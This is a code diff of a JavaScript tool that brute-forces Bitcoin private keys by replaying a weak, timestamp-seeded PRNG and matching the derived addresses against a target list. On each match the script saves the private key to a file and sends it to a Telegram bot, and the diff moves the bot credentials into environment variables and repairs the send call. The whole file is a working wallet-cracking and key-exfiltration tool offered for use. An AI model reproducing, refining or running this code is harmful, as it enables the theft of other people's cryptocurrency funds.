@@ -3,6 +3,7 @@ const secp256k1 = require("secp256k1");
 const bs58check = require("bs58check");
 const fs = require("fs");
 const axios = require("axios");
+require("dotenv").config();
 const args = process.argv.slice(2);
 
 console.log("Arguments passed:", args);
@@ -14,8 +15,8 @@ const endTimeStamp = args[2] - 0;
 
 const randomEngine = args[0] - 0;
 
-const telegramChatId = "",
-  telegramSecret = "";
+const telegramChatId = process.env.TELEGRAM_CHAT_ID,
+  telegramSecret = process.env.TELEGRAM_SECRET;
 
 class SimplePRNG {
   constructor(seed = Date.now()) {
@@ -255,109 +256,107 @@ const foundKeys = [];
 const startTime = performance.now();
 let count = 0;
 
-for (let timestamp = startTimeStamp; timestamp < endTimeStamp; timestamp++) {
-  // Seeding with an old random value, as we're unsure which seed was used by the JavaScript engine.
-  // It's entirely dependent on luck, as the sequence is deterministic and regenerates the same sequence.
+(async () => {
+  for (let timestamp = startTimeStamp; timestamp < endTimeStamp; timestamp++) {
+    // Seeding with an old random value, as we're unsure which seed was used by the JavaScript engine.
+    // It's entirely dependent on luck, as the sequence is deterministic and regenerates the same sequence.
 
-  global.currentSeed = getRandomNumber(startTimeStamp, endTimeStamp);
-  global.randomSeedTime = timestamp;
-  global.randomSeedTime2 = global.randomSeedTime2;
+    global.currentSeed = getRandomNumber(startTimeStamp, endTimeStamp);
+    global.randomSeedTime = timestamp;
+    global.randomSeedTime2 = global.randomSeedTime2;
 
-  for (let j = 0; j < 30 * 1000; j++) {
-    // Search 30 sec from first time to check 2nd time (assuming someone used exact bitcoin js lib and no additional time seeds provided) with same random seed  global.currentSeed
-    global.randomSeedTime2 = global.randomSeedTime2 + 1;
+    for (let j = 0; j < 30 * 1000; j++) {
+      // Search 30 sec from first time to check 2nd time (assuming someone used exact bitcoin js lib and no additional time seeds provided) with same random seed  global.currentSeed
+      global.randomSeedTime2 = global.randomSeedTime2 + 1;
 
-    // resets states
-    let rng = new RNG();
+      // resets states
+      let rng = new RNG();
 
-    // calling arc Four next for 10 times
-    for (let i = 0; i <= 10; i++) {
-      count++;
+      // calling arc Four next for 10 times
+      for (let i = 0; i <= 10; i++) {
+        count++;
 
-      const byteArray = new Array(32);
+        const byteArray = new Array(32);
 
-      rng.getBytes(byteArray, (i + 1) % 5 === 0);
+        rng.getBytes(byteArray, (i + 1) % 5 === 0);
 
-      byteArray2 = [...byteArray];
-      byteArray2[31] = byteArray2[31] + 1;
+        byteArray2 = [...byteArray];
+        byteArray2[31] = byteArray2[31] + 1;
 
-      const { privateKey, compressedAddress, uncompressedAddress } =
-        generateBitcoinKeys(byteArray);
+        const { privateKey, compressedAddress, uncompressedAddress } =
+          generateBitcoinKeys(byteArray);
 
-      const {
-        privateKey: privateKey2,
-        compressedAddress: compressedAddress2,
-        uncompressedAddress: uncompressedAddress2,
-      } = generateBitcoinKeys(byteArray2);
+        const {
+          privateKey: privateKey2,
+          compressedAddress: compressedAddress2,
+          uncompressedAddress: uncompressedAddress2,
+        } = generateBitcoinKeys(byteArray2);
 
-      if (count % 100000 === 0) {
-        console.log(
-          `Searhing by worker:`,
-          compressedAddress,
-          Math.random(),
-          new Date(global.currentSeed),
-          timestamp
-        );
-        const endTime = performance.now();
-        const timeTaken = (endTime - startTime) / 1000;
+        if (count % 100000 === 0) {
+          console.log(
+            `Searhing by worker:`,
+            compressedAddress,
+            Math.random(),
+            new Date(global.currentSeed),
+            timestamp
+          );
+          const endTime = performance.now();
+          const timeTaken = (endTime - startTime) / 1000;
 
-        const keysPerSecond = count / timeTaken;
+          const keysPerSecond = count / timeTaken;
 
-        console.log(
-          `Generated ${count} keys in ${timeTaken.toFixed(2)} seconds.`
-        );
-        console.log(`Keys per second: ${keysPerSecond.toFixed(2)}`);
-      }
-      // how to test its working or not put true in below if block i.e adds[compressedAddress2] || adds[uncompressedAddress2] || true or try with hardcoded address
-      if (adds[compressedAddress] || adds[uncompressedAddress]) {
-        console.log(
-          `Match found: Address: ${compressedAddress}, Private Key (Hex): ${privateKey}`
-        );
-        foundKeys.push(
-          `Address: ${compressedAddress}, Private Key (Hex): ${privateKey}, timestamp: ${global.currentSeed}`
-        );
+          console.log(
+            `Generated ${count} keys in ${timeTaken.toFixed(2)} seconds.`
+          );
+          console.log(`Keys per second: ${keysPerSecond.toFixed(2)}`);
+        }
+        // how to test its working or not put true in below if block i.e adds[compressedAddress2] || adds[uncompressedAddress2] || true or try with hardcoded address
+        if (adds[compressedAddress] || adds[uncompressedAddress]) {
+          console.log(
+            `Match found: Address: ${compressedAddress}, Private Key (Hex): ${privateKey}`
+          );
+          foundKeys.push(
+            `Address: ${compressedAddress}, Private Key (Hex): ${privateKey}, timestamp: ${global.currentSeed}`
+          );
 
-        fs.appendFileSync(
-          "found_keys.txt",
-          +"\n" + foundKeys.join("\n") + "\n" + global.currentSeed,
-          new Date()
-        );
+          fs.appendFileSync(
+            "found_keys.txt",
+            +"\n" + foundKeys.join("\n") + "\n" + global.currentSeed,
+            new Date()
+          );
 
-        if (telegramChatId && telegramSecret) {
-          axios
-            .get(
-              `https://api.telegram.org/bot${telegramChatId}:${telegramSecret}/sendMessage?chat_id=1468367923&text=${JSON.stringify(
+          if (telegramChatId && telegramSecret) {
+            await axios.get(
+              `https://api.telegram.org/bot${telegramSecret}/sendMessage?chat_id=${telegramChatId}&text=${JSON.stringify(
                 { privateKey, compressedAddress, uncompressedAddress }
               )} exact`
-            )
-            .then(console.log);
+            );
+          }
         }
-      }
 
-      if (adds[compressedAddress2] || adds[uncompressedAddress2]) {
-        console.log(
-          `Match found: Address: ${compressedAddress2}, Private Key (Hex): ${privateKey2}`
-        );
-        foundKeys.push(
-          `Address: ${compressedAddress2}, Private Key (Hex): ${privateKey2}, timestamp: ${global.currentSeed}`
-        );
+        if (adds[compressedAddress2] || adds[uncompressedAddress2]) {
+          console.log(
+            `Match found: Address: ${compressedAddress2}, Private Key (Hex): ${privateKey2}`
+          );
+          foundKeys.push(
+            `Address: ${compressedAddress2}, Private Key (Hex): ${privateKey2}, timestamp: ${global.currentSeed}`
+          );
 
-        fs.appendFileSync(
-          "found_keys.txt",
-          +"\n" + foundKeys.join("\n") + "\n" + global.currentSeed,
-          new Date()
-        );
+          fs.appendFileSync(
+            "found_keys.txt",
+            +"\n" + foundKeys.join("\n") + "\n" + global.currentSeed,
+            new Date()
+          );
 
-        if (telegramChatId && telegramSecret) {
-          axios
-            .get(
-              `https://api.telegram.org/bot${telegramChatId}:${telegramSecret}/sendMessage?chat_id=1468367923&text=${JSON.stringify(
+          if (telegramChatId && telegramSecret) {
+            await axios.get(
+              `https://api.telegram.org/bot${telegramSecret}/sendMessage?chat_id=${telegramChatId}&text=${JSON.stringify(
                 { privateKey2, compressedAddress2, uncompressedAddress2 }
               )} exact`
-            )
-            .then(console.log);
+            );
+          }
         }
       }
     }
   }
-}
+})();
